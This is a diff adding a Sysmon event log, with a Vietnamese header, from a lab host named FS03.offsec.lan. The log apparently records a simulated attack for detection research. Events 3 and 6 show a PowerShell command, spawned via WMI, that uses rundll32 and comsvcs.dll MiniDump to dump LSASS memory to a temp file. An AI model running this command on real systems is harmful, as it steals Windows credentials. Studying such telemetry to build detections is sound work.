@@ -1,0 +1,161 @@
+So su kien: 14
+Kenh: Microsoft-Windows-Sysmon/Operational
+Nguon: Microsoft-Windows-Sysmon
+Event ID: 1, 10, 11, 18, 7
+May: FS03.offsec.lan
+Khoang thoi gian: 2021-10-20 14:18:43.326380+00:00 den 2021-10-20 14:19:43.347546+00:00
+
+[1] 2021-10-20 14:18:43.326380+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:18:43.326
+    ProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ProcessId=1640
+    PipeName=\srvsvc
+    Image=C:\Windows\system32\wbem\wmiprvse.exe
+[2] 2021-10-20 14:18:43.326380+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:18:43.326
+    ProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ProcessId=1640
+    PipeName=\srvsvc
+    Image=C:\Windows\system32\wbem\wmiprvse.exe
+[3] 2021-10-20 14:18:55.808586+00:00 EventID=1 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    UtcTime=2021-10-20 14:18:55.808
+    ProcessGuid={7cf65fc7-254f-6170-9402-000000001200}
+    ProcessId=2508
+    Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    FileVersion=6.3.9600.17415 (winblue_r4.141028-1500)
+    Description=Windows PowerShell
+    Product=Microsoft® Windows® Operating System
+    Company=Microsoft Corporation
+    OriginalFileName=PowerShell.EXE
+    CommandLine=powershell.exe -NoP -C "C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump (Get-Process lsass).Id \Windows\Temp\76nivOxA.dmp full;Wait-Process -Id (Get-Process rundll32).id"
+    CurrentDirectory=C:\
+    User=OFFSEC\admmig
+    LogonGuid={7cf65fc7-254f-6170-c8ee-690200000000}
+    LogonId=0x000000000269eec8
+    TerminalSessionId=0
+    IntegrityLevel=High
+    Hashes=SHA1=9F1E24917EF96BBB339F4E2A226ACAFD1009F47B,MD5=C031E215B8B08C752BF362F6D4C5D3AD,SHA256=840E1F9DC5A29BEBF01626822D7390251E9CF05BB3560BA7B68BDB8A41CF08E3,IMPHASH=099B747A4A31983374E54912D4BB7C44
+    ParentProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ParentProcessId=1640
+    ParentImage=C:\Windows\System32\wbem\WmiPrvSE.exe
+    ParentCommandLine=C:\Windows\system32\wbem\wmiprvse.exe -secured -Embedding
+[4] 2021-10-20 14:18:55.855457+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:18:55.855
+    ProcessGuid={7cf65fc7-254f-6170-9402-000000001200}
+    ProcessId=2508
+    PipeName=\srvsvc
+    Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+[5] 2021-10-20 14:18:55.871078+00:00 EventID=7 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    UtcTime=2021-10-20 14:18:55.871
+    ProcessGuid={7cf65fc7-254f-6170-9402-000000001200}
+    ProcessId=2508
+    Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    ImageLoaded=C:\Windows\assembly\NativeImages_v4.0.30319_64\System.Manaa57fc8cc#\3e50931f5376ebab490b124f3f46dd45\System.Management.Automation.ni.dll
+    FileVersion=6.3.9600.19170
+    Description=System.Management.Automation
+    Product=Microsoft (R) Windows (R) Operating System
+    Company=Microsoft Corporation
+    OriginalFileName=System.Management.Automation.dll
+    Hashes=SHA1=BFDFC46117000B652897F1DE8084FBB9EAA66384,MD5=6EF679145F15A8E54FBF9B23A25A6F21,SHA256=240674945FF5175A14E5DF6DEB2AECD04231911DE9103CA34F6D327C4FF86732,IMPHASH=00000000000000000000000000000000
+    Signed=false
+    Signature=-
+    SignatureStatus=Unavailable
+[6] 2021-10-20 14:18:56.089838+00:00 EventID=1 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    UtcTime=2021-10-20 14:18:56.089
+    ProcessGuid={7cf65fc7-2550-6170-9602-000000001200}
+    ProcessId=2860
+    Image=C:\Windows\System32\rundll32.exe
+    FileVersion=6.3.9600.17415 (winblue_r4.141028-1500)
+    Description=Windows host process (Rundll32)
+    Product=Microsoft® Windows® Operating System
+    Company=Microsoft Corporation
+    OriginalFileName=RUNDLL32.EXE
+    CommandLine="C:\Windows\System32\rundll32.exe" C:\Windows\System32\comsvcs.dll MiniDump 512 \Windows\Temp\76nivOxA.dmp full
+    CurrentDirectory=C:\
+    User=OFFSEC\admmig
+    LogonGuid={7cf65fc7-254f-6170-c8ee-690200000000}
+    LogonId=0x000000000269eec8
+    TerminalSessionId=0
+    IntegrityLevel=High
+    Hashes=SHA1=D4AC232D507769FFD004439C15302916A40D9831,MD5=6C308D32AFA41D26CE2A0EA8F7B79565,SHA256=5CC2C563D89257964C4B446F54AFE1E57BBEE49315A9FC001FF5A6BCB6650393,IMPHASH=156B2AC675B1B9202AF35C643105610C
+    ParentProcessGuid={7cf65fc7-254f-6170-9402-000000001200}
+    ParentProcessId=2508
+    ParentImage=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    ParentCommandLine=powershell.exe -NoP -C "C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump (Get-Process lsass).Id \Windows\Temp\76nivOxA.dmp full;Wait-Process -Id (Get-Process rundll32).id"
+[7] 2021-10-20 14:18:56.105457+00:00 EventID=11 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=-
+    UtcTime=2021-10-20 14:18:56.105
+    ProcessGuid={7cf65fc7-2550-6170-9602-000000001200}
+    ProcessId=2860
+    Image=C:\Windows\System32\rundll32.exe
+    TargetFilename=C:\Windows\Temp\76nivOxA.dmp
+    CreationUtcTime=2021-10-20 14:18:56.105
+[8] 2021-10-20 14:18:56.105457+00:00 EventID=10 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=-
+    UtcTime=2021-10-20 14:18:56.105
+    SourceProcessGUID={7cf65fc7-2550-6170-9602-000000001200}
+    SourceProcessId=2860
+    SourceThreadId=544
+    SourceImage=C:\Windows\System32\rundll32.exe
+    TargetProcessGUID={7cf65fc7-6649-6165-0b00-000000001200}
+    TargetProcessId=512
+    TargetImage=C:\Windows\system32\lsass.exe
+    GrantedAccess=0x001fffff
+    CallTrace=C:\Windows\SYSTEM32\ntdll.dll+909ba|C:\Windows\SYSTEM32\ntdll.dll+80498|C:\Windows\system32\KERNEL32.DLL+1c804|C:\Windows\system32\KERNEL32.DLL+1c247|C:\Windows\SYSTEM32\dbghelp.dll+1244d8|C:\Windows\...
+[9] 2021-10-20 14:19:03.334238+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:19:03.334
+    ProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ProcessId=1640
+    PipeName=\srvsvc
+    Image=C:\Windows\system32\wbem\wmiprvse.exe
+[10] 2021-10-20 14:19:03.334238+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:19:03.334
+    ProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ProcessId=1640
+    PipeName=\srvsvc
+    Image=C:\Windows\system32\wbem\wmiprvse.exe
+[11] 2021-10-20 14:19:23.345560+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:19:23.345
+    ProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ProcessId=1640
+    PipeName=\srvsvc
+    Image=C:\Windows\system32\wbem\wmiprvse.exe
+[12] 2021-10-20 14:19:23.345560+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:19:23.345
+    ProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ProcessId=1640
+    PipeName=\srvsvc
+    Image=C:\Windows\system32\wbem\wmiprvse.exe
+[13] 2021-10-20 14:19:43.347546+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:19:43.347
+    ProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ProcessId=1640
+    PipeName=\srvsvc
+    Image=C:\Windows\system32\wbem\wmiprvse.exe
+[14] 2021-10-20 14:19:43.347546+00:00 EventID=18 Channel=Microsoft-Windows-Sysmon/Operational Provider=Microsoft-Windows-Sysmon Computer=FS03.offsec.lan
+    RuleName=[da-xoa-chu-thich-RuleName-cua-Sysmon]
+    EventType=ConnectPipe
+    UtcTime=2021-10-20 14:19:43.347
+    ProcessGuid={7cf65fc7-665f-6165-2000-000000001200}
+    ProcessId=1640
+    PipeName=\srvsvc
+    Image=C:\Windows\system32\wbem\wmiprvse.exe
